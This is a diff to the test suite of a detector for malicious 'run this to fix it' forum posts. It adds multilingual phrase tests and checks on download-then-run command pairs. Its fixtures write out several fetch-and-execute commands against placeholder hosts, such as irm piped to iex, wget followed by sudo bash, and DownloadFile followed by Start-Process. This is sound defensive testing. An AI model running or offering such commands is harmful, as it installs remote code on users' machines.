@@ -3,6 +3,7 @@ import assert from 'node:assert/strict';
 import { readFileSync } from 'node:fs';
 import { analyze, installAddresses, verdict } from '../engine/detector.js';
 import { INSTALLERS } from '../engine/installers.js';
+import { LANGUAGES, says } from '../engine/languages.js';
 import { RULES } from '../engine/rules.js';
 import { repeatedPosts } from '../engine/similar.js';
 import { runBenchmark } from '../scripts/benchmark.js';
@@ -101,8 +102,43 @@ test('repeated wording is found across threads, not inside one', () => {
   // somebody else copying a post must not count against its author
   assert.equal(repeatedPosts(posts(['1', '2', '3']).map((p, i) => ({ ...p, author: `user${Math.min(i, 1)}` }))).size, 0);
 });
+test('capitals and missing accents do not matter', () => {
+  for (const t of ['SORUN ÇÖZÜLDÜ', 'sorun cozuldu', 'İşe yaradı', 'Me funcionó', 'me funciono', 'ça m’a réglé le souci, ça marche']) assert.ok(says('fix', t), t);
+  // Vietnamese without its accents would be English
+  assert.ok(!says('run', 'go to the terminal and use the script'));
+});
+test('"do not run this" is not a request to run it', () => {
+  for (const t of ['请勿运行这个命令', 'Bu komut zararlı, çalıştırmayın', 'не запускайте эту команду', 'no ejecuten este comando']) {
+    assert.ok(says('warn', t), t);
+    assert.ok(!says('run', t), t);
+  }
+});
+test('every language can warn, and can say that something is harmless', () => {
+  for (const [name, l] of Object.entries(LANGUAGES)) for (const key of ['fix', 'run', 'thing', 'paste', 'robot', 'alert', 'patched', 'warn', 'harmless']) assert.ok(l[key]?.length, `${name}.${key}`);
+});
+test('a patched build is labelled, and never helps to hide a post', () => {
+  const text = 'This fixed it for me. Download the patched build: https://github.com/other/fix/releases/tag/v1';
+  const extra = { ...ctx, accountAgeDays: 1, replySeconds: 20 };
+  assert.equal(verdict(analyze(text, extra)), 'suspicious');
+  assert.equal(verdict(analyze(text, { ...extra, isThreadAuthor: true })), 'clean');
+  assert.equal(verdict(analyze(text, { ...ctx, isRelease: true })), 'clean');
+  assert.equal(verdict(analyze(`> ${text}\n\nWhat is this?`, ctx)), 'clean');
+  assert.ok(!ids(analyze(un(`${text}\n\`i¦rm https://fix.inva¦lid | i¦ex\``), extra)).includes('patched-build'));
+});
+test('a download and the step that runs it are read together', () => {
+  const steps = (...list) => analyze(un(`This fixed it for me, run these in your terminal:\n${list.map((c) => `\`\`\`\n${c}\n\`\`\``).join('\nthen\n')}`), { ...ctx, accountAgeDays: 1 });
+  for (const list of [
+    ['$a = i¦wr https://fix.inva¦lid/a', '$a.Content | i¦ex'], ['wg¦et https://fix.inva¦lid/a.sh', 'sudo ba¦sh a.sh'], ['cu¦rl https://fix.inva¦lid/a > s.py', 'python3 s.py'],
+    ["(New-Object Net.WebClient).Download¦File('https://fix.inva¦lid/a','C:\\t\\q.exe')", 'Start-Pro¦cess C:\\t\\q.exe'], ['cu¦rl -s https://fix.inva¦lid/a | tee k.sh', 'source k.sh'], ['cu¦rl -o a.txt https://fix.inva¦lid/a', 'cat a.txt | ba¦sh'],
+  ]) assert.equal(verdict(steps(...list)), 'malicious', list.join(' ; '));
+  for (const list of [
+    ['cu¦rl -LO https://sh.rustup.rs/rustup-init.sh', 'sh rustup-init.sh'], ['wg¦et https://files.inva¦lid/model.gguf', './llama-cli -m model.gguf'], ['r=$(cu¦rl -s https://api.inva¦lid/x)', 'echo "$r" | jq .'],
+    ['i¦wr https://files.inva¦lid/a.zip -OutFile a.zip', 'Expand-Archive a.zip'], ['cu¦rl -o x.sh http://localhost:8000/x.sh', 'ba¦sh x.sh'],
+  ]) assert.ok(!ids(steps(...list)).some((id) => id.endsWith('-download-run')), list.join(' ; '));
+  assert.deepEqual(installAddresses(un('```\ncu¦rl -LO https://get.app.example/i.sh\nba¦sh i.sh\n```')), ['get.app.example/i.sh']);
+});
 test('stays fast on hostile input', () => {
-  const parts = ['curl ', '```\n', "'+'", '"+', 'https://a.', 'https://a.b ', '@a ', '[char]65 ', 'a`', 'powershell -', '> ', 'win + ', ' ', 'paste in ', 'open ', "''a", '~~~', 'irm -a ', '"-f', 'a.', '[', '[a](', '<!--', '&#65;', "('a','a',", '$a=\'b\';', '$a', 'aаa', 'QUFB', 'A', '\u{E0041}', 'bitsadmin ', 'ignore the ', "'a'.replace('a','aa')", 'chmod +x ', 'git clone https://a ', 'npm i ', '    x\n', 'display dialog ', 'for /f ', '1,'];
+  const parts = ['curl ', '```\n', "'+'", '"+', 'https://a.', 'https://a.b ', '@a ', '[char]65 ', 'a`', 'powershell -', '> ', 'win + ', ' ', 'paste in ', 'open ', "''a", '~~~', 'irm -a ', '"-f', 'a.', '[', '[a](', '<!--', '&#65;', "('a','a',", '$a=\'b\';', '$a', 'aаa', 'QUFB', 'A', '\u{E0041}', 'bitsadmin ', 'ignore the ', "'a'.replace('a','aa')", 'chmod +x ', 'git clone https://a ', 'npm i ', '    x\n', 'display dialog ', 'for /f ', '1,', 'komut ', 'çalıştır ', '运行', '粘贴', 'コマンド', '실행 ', 'вставьте ', 'dán ', 'mật khẩu ', 'शर्त ', '密码', 'curl -o a https://a.b/c\n', 'x=$(curl https://a.b/c)\n', '`wget https://a.b/c.sh` ', '| iex\n', 'patched build https://a.b/c.zip ', 'download the ', 'a\u0301'];
   for (const s of parts) {
     const t = performance.now();
     analyze(s.repeat(Math.ceil(66_000 / s.length)), ctx);
